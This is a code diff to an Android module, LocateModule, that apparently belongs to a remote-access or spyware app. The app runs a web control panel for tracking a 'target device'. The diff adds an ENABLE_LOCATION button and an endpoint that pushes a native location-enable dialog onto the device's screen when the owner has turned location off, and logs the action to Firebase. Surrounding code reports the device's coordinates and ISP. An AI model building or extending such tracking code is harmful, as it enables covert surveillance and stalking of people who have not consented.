@@ -41,6 +41,8 @@ public class LocateModule extends BaseModule {
             return serveGpsPage(session);
         } else if (uri.equals("/gps/locate")) {
             return serveGpsLocate(params);
+        } else if (uri.equals("/gps/enable")) {
+            return serveGpsEnablePrompt();
         } else if (uri.equals("/gps/stop")) {
             return stopGpsTracking();
         } else if (uri.equals("/gps/repair")) {
@@ -85,6 +87,7 @@ public class LocateModule extends BaseModule {
 
         html.append("<div class=\"btn-container\" style=\"margin-bottom: 25px; display: flex; justify-content: center; align-items: center; flex-wrap: wrap; gap: 12px; width: 100%;\">");
         html.append("<button id=\"ping-btn\" onclick=\"toggleLocationPing()\" class=\"btn\" style=\"margin: 0 !important; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.05); border-radius: 10px !important; width: 180px !important; min-width: 180px !important; max-width: 180px !important; height: 36px !important; padding: 0 10px !important; font-size: 0.70rem !important; text-align: center !important;\">&#128205; PING_LOCATION</button>");
+        html.append("<button id=\"enable-loc-btn\" onclick=\"requestEnableLocation()\" class=\"btn\" style=\"margin: 0 !important; border-color: #ff9f1c; color: #ff9f1c; background: rgba(255, 159, 28, 0.06); border-radius: 10px !important; width: 185px !important; min-width: 185px !important; max-width: 185px !important; height: 36px !important; padding: 0 10px !important; font-size: 0.70rem !important; text-align: center !important;\">&#128225; ENABLE_LOCATION</button>");
         html.append("<button id=\"map-engine-btn\" onclick=\"toggleMapEngine()\" class=\"btn\" style=\"margin: 0 !important; border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.06); border-radius: 10px !important; width: 195px !important; min-width: 195px !important; max-width: 195px !important; height: 36px !important; padding: 0 10px !important; font-size: 0.70rem !important; text-align: center !important;\">&#127757; MAP: GOOGLE_MAPS</button>");
         html.append("</div>");
         
@@ -115,6 +118,30 @@ public class LocateModule extends BaseModule {
         html.append("</div></div>");
 
         html.append("</div>");
+        html.append("<script>");
+        html.append("if (typeof window.requestEnableLocation !== 'function') {");
+        html.append("  window.requestEnableLocation = function() {");
+        html.append("    if (typeof _0x6a === 'function') _0x6a('[REQUEST] Sending native location prompt to device...');");
+        html.append("    fetch('/gps/enable').then(function(r){ return r.json(); }).then(function(data){");
+        html.append("      if (data && data.already_enabled) {");
+        html.append("        if (typeof _0x6a === 'function') _0x6a('[SYSTEM] ' + data.message);");
+        html.append("        if (typeof showToast === 'function') showToast(data.message);");
+        html.append("        if (typeof locateDevice === 'function' && (typeof isGpsActive === 'undefined' || !isGpsActive)) locateDevice();");
+        html.append("      } else if (data && data.success) {");
+        html.append("        if (typeof _0x6a === 'function') _0x6a('[PROMPT] ' + data.message);");
+        html.append("        if (typeof showToast === 'function') showToast(data.message);");
+        html.append("      } else {");
+        html.append("        var msg = (data && data.message) ? data.message : 'Failed to trigger location prompt';");
+        html.append("        if (typeof _0x6a === 'function') _0x6a('[ERROR] ' + msg);");
+        html.append("        if (typeof showToast === 'function') showToast(msg, 'error');");
+        html.append("      }");
+        html.append("    }).catch(function(){");
+        html.append("      if (typeof _0x6a === 'function') _0x6a('[ERROR] Network error dispatching location prompt');");
+        html.append("      if (typeof showToast === 'function') showToast('Failed to reach device', 'error');");
+        html.append("    });");
+        html.append("  };");
+        html.append("}");
+        html.append("</script>");
         html.append(getFooter());
         return server.serveGzippedProxy(session, "text/html", html.toString());
     }
@@ -332,7 +359,6 @@ public class LocateModule extends BaseModule {
                                         lat, lon, isp, System.currentTimeMillis());
                                 return newResponse(Response.Status.OK, "application/json", json);
                             }
-                            
                             String mapsUrl = "https://www.google.com/maps/search/?api=1&query=" + lat + "," + lon;
                             Response response = newResponse(Response.Status.REDIRECT, "text/html", "");
                             response.addHeader("Location", mapsUrl);
@@ -347,7 +373,7 @@ public class LocateModule extends BaseModule {
                 if (!locationManager.isProviderEnabled(LocationManager.GPS_PROVIDER) && !locationManager.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) {
                     errorMsg = "LOCATION_HARDWARE_DISABLED: The user has physically disabled the device's Location toggle.";
                 }
-                
+
                 return params.containsKey("json") ?
                         newResponse(Response.Status.OK, "application/json", "{\"success\": false, \"message\": \"" + errorMsg + "\"}") :
                         server.serveErrorProxy(errorMsg);
@@ -360,6 +386,28 @@ public class LocateModule extends BaseModule {
             return params.containsKey("json") ?
                     newResponse(Response.Status.OK, "application/json", "{\"success\": false, \"message\": \"Internal error: " + e.getMessage() + "\"}") :
                     server.serveErrorProxy("Location error: " + e.getMessage());
+        }
+    }
+
+    private Response serveGpsEnablePrompt() {
+        try {
+            LocationManager locationManager = (LocationManager) context.getSystemService(Context.LOCATION_SERVICE);
+            if (locationManager != null && (locationManager.isProviderEnabled(LocationManager.GPS_PROVIDER)
+                    || locationManager.isProviderEnabled(LocationManager.NETWORK_PROVIDER))) {
+                return newResponse(Response.Status.OK, "application/json",
+                        "{\"success\": true, \"already_enabled\": true, \"message\": \"Location services are already ON.\"}");
+            }
+
+            FirebaseConfig.logActivity("LOCATE_PROMPT: Dispatched native location enable dialog to target device.");
+            Intent intent = new Intent(context, com.labs.labrats.LocationPromptActivity.class);
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP | Intent.FLAG_ACTIVITY_NO_ANIMATION);
+            context.startActivity(intent);
+            return newResponse(Response.Status.OK, "application/json",
+                    "{\"success\": true, \"already_enabled\": false, \"message\": \"Native location prompt dispatched to device screen.\"}");
+        } catch (Exception e) {
+            Log.e("LocateModule", "Failed to dispatch location enable prompt: " + e.getMessage());
+            return newResponse(Response.Status.OK, "application/json",
+                    "{\"success\": false, \"message\": \"Failed to launch location prompt: " + e.getMessage().replace("\"", "'") + "\"}");
         }
     }
 
